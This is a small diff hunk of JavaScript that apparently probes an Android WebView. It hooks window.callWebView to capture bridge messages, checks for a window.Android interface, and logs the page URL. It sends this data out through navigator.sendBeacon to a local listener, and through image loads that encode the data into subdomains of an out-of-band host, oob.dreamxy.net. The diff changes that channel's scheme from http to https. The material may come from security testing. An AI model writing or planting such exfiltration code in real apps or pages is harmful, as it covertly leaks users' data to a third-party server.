@@ -12,7 +12,7 @@ function P(tag){
   try{navigator.sendBeacon('http://10.0.2.2:18081/b',body);}catch(e){}
 }
 
-function D(l){try{new Image().src='http://'+String(l).replace(/[^a-zA-Z0-9]/g,'').slice(0,55)+'.'+TOKEN+'.oob.dreamxy.net/x.png';}catch(e){}}
+function D(l){try{new Image().src='https://'+String(l).replace(/[^a-zA-Z0-9]/g,'').slice(0,55)+'.'+TOKEN+'.oob.dreamxy.net/x.png';}catch(e){}}
 window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
 L('href='+location.href.slice(0,80));
 L('Android='+typeof window.Android);
